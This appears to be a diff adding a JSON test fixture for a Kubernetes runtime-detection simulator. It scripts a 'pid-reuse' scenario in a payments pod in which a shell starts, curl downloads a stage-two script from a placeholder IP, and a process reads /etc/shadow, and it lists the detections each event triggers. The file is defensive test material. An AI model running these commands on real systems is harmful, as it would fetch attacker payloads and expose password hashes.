@@ -1,0 +1,104 @@
+{
+  "scenario": "pid-reuse",
+  "generated_by": "npm run fixtures:gen (tools/simulator/src/fixtures.ts): real rules, no database",
+  "start": "2026-01-15T14:02:11.000Z",
+  "pods": [
+    {
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "namespace": "payments",
+      "pod_name": "payments-7d9f-xk2lp",
+      "workload_kind": "Deployment",
+      "workload_name": "payments",
+      "privileged": false,
+      "container_id": "aaaaaaaaaaaa"
+    }
+  ],
+  "events": [
+    {
+      "event_id": "e4000000-0000-4000-8000-000000000000",
+      "event_time": "2026-01-15T14:02:11.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "container_id": "aaaaaaaaaaaa",
+      "process": {
+        "pid": 214,
+        "ppid": 1,
+        "name": "bash",
+        "parentName": "sh",
+        "exePath": "/bin/bash",
+        "cmdline": "bash",
+        "pidView": "container"
+      }
+    },
+    {
+      "event_id": "e4000000-0000-4000-8000-000000000001",
+      "event_time": "2026-01-15T14:02:14.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "container_id": "aaaaaaaaaaaa",
+      "process": {
+        "pid": 4242,
+        "ppid": 214,
+        "name": "curl",
+        "parentName": "bash",
+        "exePath": "/usr/bin/curl",
+        "cmdline": "curl -fsSL http://203.0.113.9/stage2.sh -o /tmp/stage2.sh",
+        "pidView": "container"
+      }
+    },
+    {
+      "event_id": "e4000000-0000-4000-8000-000000000002",
+      "event_time": "2026-01-15T14:02:26.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "container_id": "aaaaaaaaaaaa",
+      "process": {
+        "pid": 4242,
+        "ppid": 214,
+        "name": "cat",
+        "parentName": "bash",
+        "exePath": "/bin/cat",
+        "cmdline": "cat /etc/shadow",
+        "pidView": "container"
+      }
+    }
+  ],
+  "detections": [
+    {
+      "detection_id": "d4000000-0000-4000-8000-000000000000",
+      "event_id": "e4000000-0000-4000-8000-000000000000",
+      "event_time": "2026-01-15T14:02:11.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "rule_id": "KS-RT-001",
+      "rule_name": "Shell started in a container",
+      "category": "shell_execution",
+      "stage": "execution",
+      "score": 50,
+      "suppressed": false,
+      "reason": "Shell bash started in payments (payments, pod payments-7d9f-xk2lp). Production containers rarely need one."
+    },
+    {
+      "detection_id": "d4000000-0000-4000-8000-000000000001",
+      "event_id": "e4000000-0000-4000-8000-000000000001",
+      "event_time": "2026-01-15T14:02:14.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "rule_id": "KS-RT-002",
+      "rule_name": "Download or network tool run in a container",
+      "category": "suspicious_process",
+      "stage": "command_and_control",
+      "score": 55,
+      "suppressed": false,
+      "reason": "curl ran in payments (payments): curl -fsSL http://203.0.113.9/stage2.sh -o /tmp/stage2.sh"
+    },
+    {
+      "detection_id": "d4000000-0000-4000-8000-000000000002",
+      "event_id": "e4000000-0000-4000-8000-000000000002",
+      "event_time": "2026-01-15T14:02:26.000Z",
+      "pod_uid": "0a0a0a0a-0000-4000-8000-00000000000a",
+      "rule_id": "KS-RT-004",
+      "rule_name": "Sensitive credential file read",
+      "category": "sensitive_file_access",
+      "stage": "credential_access",
+      "score": 80,
+      "suppressed": false,
+      "reason": "cat read /etc/shadow in payments (payments)."
+    }
+  ]
+}
